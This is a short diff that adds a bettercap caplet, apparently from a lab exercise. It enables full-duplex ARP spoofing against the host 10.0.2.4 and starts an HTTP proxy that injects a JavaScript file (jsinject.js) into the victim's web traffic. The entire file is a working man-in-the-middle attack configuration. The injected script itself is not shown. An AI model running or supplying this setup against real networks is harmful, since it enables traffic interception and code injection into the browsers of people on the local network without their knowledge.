@@ -1,0 +1,7 @@
+set arp.spoof.fullduplex true
+#Target IP
+set arp.spoof.targets 10.0.2.4
+set http.proxy.script jsinject.js
+http.proxy on
+sleep 1
+arp.spoof on
